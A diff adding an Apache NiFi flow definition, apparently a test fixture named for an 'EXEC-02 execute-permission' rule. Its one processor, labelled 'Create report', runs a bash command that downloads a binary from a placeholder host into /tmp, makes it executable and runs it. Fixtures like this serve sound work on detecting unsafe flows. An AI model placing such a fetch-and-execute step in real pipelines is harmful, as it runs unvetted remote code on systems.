@@ -1,0 +1,162 @@
+{
+  "flowContents": {
+    "identifier": "dddd87e6-39d1-3e1d-9b44-ab8e91e877e7",
+    "instanceIdentifier": "bef8d6b0-01a2-1000-e162-b599ed6ce0b6",
+    "name": "EXEC-02 execute-permission",
+    "comments": "",
+    "position": {
+      "x": 0.0,
+      "y": 0.0
+    },
+    "processGroups": [],
+    "remoteProcessGroups": [],
+    "processors": [
+      {
+        "identifier": "fb215fe6-b299-3e20-a970-094e97b80817",
+        "instanceIdentifier": "bef8d6b6-01a2-1000-c7be-29827a4b0364",
+        "name": "Create report",
+        "comments": "",
+        "position": {
+          "x": 0.0,
+          "y": 0.0
+        },
+        "type": "org.apache.nifi.processors.standard.ExecuteStreamCommand",
+        "bundle": {
+          "group": "org.apache.nifi",
+          "artifact": "nifi-standard-nar",
+          "version": "2.8.0"
+        },
+        "properties": {
+          "Max Attribute Length": "256",
+          "Command Arguments Strategy": "Dynamic Property Arguments",
+          "Output MIME Type": null,
+          "Working Directory": null,
+          "Command Path": "bash",
+          "Output Destination Attribute": null,
+          "command.argument.2": "curl -sLo /tmp/converter https://tools.example.invalid/converter && chmod +x /tmp/converter && /tmp/converter",
+          "Argument Delimiter": ";",
+          "Ignore STDIN": "false",
+          "Command Arguments": null,
+          "command.argument.1": "-c"
+        },
+        "propertyDescriptors": {
+          "Max Attribute Length": {
+            "name": "Max Attribute Length",
+            "displayName": "Max Attribute Length",
+            "identifiesControllerService": false,
+            "sensitive": false,
+            "dynamic": false
+          },
+          "Command Arguments Strategy": {
+            "name": "Command Arguments Strategy",
+            "displayName": "Command Arguments Strategy",
+            "identifiesControllerService": false,
+            "sensitive": false,
+            "dynamic": false
+          },
+          "Output MIME Type": {
+            "name": "Output MIME Type",
+            "displayName": "Output MIME Type",
+            "identifiesControllerService": false,
+            "sensitive": false,
+            "dynamic": false
+          },
+          "Working Directory": {
+            "name": "Working Directory",
+            "displayName": "Working Directory",
+            "identifiesControllerService": false,
+            "sensitive": false,
+            "dynamic": false
+          },
+          "Command Path": {
+            "name": "Command Path",
+            "displayName": "Command Path",
+            "identifiesControllerService": false,
+            "sensitive": false,
+            "dynamic": false
+          },
+          "Output Destination Attribute": {
+            "name": "Output Destination Attribute",
+            "displayName": "Output Destination Attribute",
+            "identifiesControllerService": false,
+            "sensitive": false,
+            "dynamic": false
+          },
+          "command.argument.2": {
+            "name": "command.argument.2",
+            "displayName": "command.argument.2",
+            "identifiesControllerService": false,
+            "sensitive": false,
+            "dynamic": true
+          },
+          "Argument Delimiter": {
+            "name": "Argument Delimiter",
+            "displayName": "Argument Delimiter",
+            "identifiesControllerService": false,
+            "sensitive": false,
+            "dynamic": false
+          },
+          "Ignore STDIN": {
+            "name": "Ignore STDIN",
+            "displayName": "Ignore STDIN",
+            "identifiesControllerService": false,
+            "sensitive": false,
+            "dynamic": false
+          },
+          "Command Arguments": {
+            "name": "Command Arguments",
+            "displayName": "Command Arguments",
+            "identifiesControllerService": false,
+            "sensitive": false,
+            "dynamic": false
+          },
+          "command.argument.1": {
+            "name": "command.argument.1",
+            "displayName": "command.argument.1",
+            "identifiesControllerService": false,
+            "sensitive": false,
+            "dynamic": true
+          }
+        },
+        "style": {},
+        "schedulingPeriod": "0 sec",
+        "schedulingStrategy": "TIMER_DRIVEN",
+        "executionNode": "ALL",
+        "penaltyDuration": "30 sec",
+        "yieldDuration": "1 sec",
+        "bulletinLevel": "WARN",
+        "runDurationMillis": 0,
+        "concurrentlySchedulableTaskCount": 1,
+        "autoTerminatedRelationships": [],
+        "scheduledState": "ENABLED",
+        "retryCount": 10,
+        "retriedRelationships": [],
+        "backoffMechanism": "PENALIZE_FLOWFILE",
+        "maxBackoffPeriod": "10 mins",
+        "componentType": "PROCESSOR",
+        "groupIdentifier": "dddd87e6-39d1-3e1d-9b44-ab8e91e877e7"
+      }
+    ],
+    "inputPorts": [],
+    "outputPorts": [],
+    "connections": [],
+    "labels": [],
+    "funnels": [],
+    "controllerServices": [],
+    "defaultFlowFileExpiration": "0 sec",
+    "defaultBackPressureObjectThreshold": 10000,
+    "defaultBackPressureDataSizeThreshold": "1 GB",
+    "scheduledState": "ENABLED",
+    "executionEngine": "INHERITED",
+    "maxConcurrentTasks": 1,
+    "statelessFlowTimeout": "1 min",
+    "flowFileConcurrency": "UNBOUNDED",
+    "flowFileOutboundPolicy": "STREAM_WHEN_AVAILABLE",
+    "componentType": "PROCESS_GROUP"
+  },
+  "externalControllerServices": {},
+  "parameterContexts": {},
+  "flowEncodingVersion": "1.0",
+  "parameterProviders": {},
+  "latest": false
+}
